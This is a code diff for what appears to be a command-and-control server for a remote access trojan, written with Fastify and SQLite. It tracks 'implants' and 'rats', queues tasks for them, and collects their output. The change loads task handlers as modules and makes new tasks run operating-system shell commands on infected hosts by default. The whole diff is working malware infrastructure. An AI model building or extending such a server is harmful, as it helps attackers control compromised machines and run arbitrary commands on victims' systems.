@@ -32,7 +32,7 @@ fastify.register(fastify_oas, swagger)
 //database setup
 import Database from 'better-sqlite3'
 import { resolve } from "path"
-const db = new Database('./db/nest.db', { verbose: console.log })
+global.db = new Database('./db/nest.db', { verbose: console.log })
 
 let implant_setup = db.prepare(`
   CREATE TABLE IF NOT EXISTS implants (
@@ -61,38 +61,18 @@ let task_setup = db.prepare(`
   CREATE TABLE IF NOT EXISTS tasks (
     id TEXT PRIMARY KEY,
     rat_id TEXT,
-    module TEXT,
+    task_handler TEXT,
     parameters TEXT,
     output TEXT,
     scheduled_at INTEGER,
+    retrieved_at INTEGER,
     completed_at INTEGER
   )
 `)
 task_setup.run()
 
 //Create object to store active implant handlers
-var active_implant_handlers = {}
-
-//Task Handler Constructor
-class TaskHandler {
-  constructor(task) {
-    this.task = task
-  }
-  getTask = async function (req, res) {
-    let payload = this.task.parameters
-    let instruction = Buffer.from(payload).toString('base64')
-    //add our task id to the payload
-    instruction = `${this.task.id}:${instruction}`
-    res.send(instruction)
-  }
-  taskIO = async function (req, res) {
-    console.log(`Task:${this.task.id} reponded with ${Buffer.from(req.body, 'base64').toString('utf8')}`);
-    let task_io = db.prepare(`UPDATE tasks SET (output, completed_at) = ($output, $completed_at) WHERE id = $task_id`)
-    task_io.run({ task_id: this.task.id, output: Buffer.from(req.body, 'base64').toString('utf8'), completed_at: Date.now() })
-    res.type('text/plain').send('success')
-    delete active_implant_handlers[this.task.id]
-  }
-}
+global.active_implant_handlers = {}
 
 fastify.route({
   method: ['GET'],
@@ -147,11 +127,12 @@ fastify.route({
       let rat_update = db.prepare(`UPDATE rats SET last_seen = $last_seen WHERE id = $rat_id`)
       rat_update.run({ rat_id, last_seen: Date.now() })
       //Check if the rat has a task waiting
-      let get_current_task = db.prepare(`SELECT id, parameters FROM tasks WHERE completed_at=0 AND rat_id=$rat_id`)
+      let get_current_task = db.prepare(`SELECT id, task_handler, parameters FROM tasks WHERE completed_at=0 AND rat_id=$rat_id`)
       let current_task = get_current_task.get({ rat_id: rat_id })
       if (current_task != undefined) {
         let task_id = current_task.id
         console.log(current_task)
+        let {TaskHandler} = await import(current_task.task_handler)
         active_implant_handlers[task_id] = new TaskHandler(current_task)
         active_implant_handlers[task_id].getTask(req, reply)
       } else {
@@ -185,11 +166,13 @@ fastify.route({
   },
   handler: async function (req, reply) {
     let task_id = req.params.task_id;
-    active_implant_handlers[task_id].taskIO(req, reply)
-    // console.log(`Task:${task_id} reponded with ${Buffer.from(req.body, 'base64').toString('utf8')}`);
-    // let task_io = db.prepare(`UPDATE tasks SET (output, completed_at) = ($output, $completed_at) WHERE id = $task_id`)
-    // task_io.run({ task_id: task_id, output: Buffer.from(req.body, 'base64').toString('utf8'), completed_at: Date.now() })
-    // reply.type('text/plain').send('success')
+    let task_handler = active_implant_handlers[task_id]
+    if (task_handler) {
+      task_handler.taskIO(req, reply)
+    }
+    else {
+      reply.type('text/plain').send('')
+    }
   }
 })
 
@@ -213,14 +196,16 @@ fastify.route({
     let rat_id = req.params.rat_id;
     let new_task = req.body
     let add_task = db.prepare(`
-      INSERT INTO tasks (id, rat_id, parameters, scheduled_at, completed_at) 
-      VALUES ($id, $rat_id, $parameters, $scheduled_at, $completed_at)
+      INSERT INTO tasks (id, rat_id, task_handler, parameters, scheduled_at, retrieved_at, completed_at) 
+      VALUES ($id, $rat_id, $task_handler, $parameters, $scheduled_at, $retrieved_at, $completed_at)
   `)
     add_task.run({
       id: task_id,
       rat_id: rat_id,
-      parameters: new_task,
+      task_handler: "./modules/os_shell/shell_command/TaskHandler.js",
+      parameters: JSON.stringify({command: new_task}),
       scheduled_at: Date.now(),
+      retrieved_at: 0,
       completed_at: 0
     })
     reply.type('text/plain').send('added task')
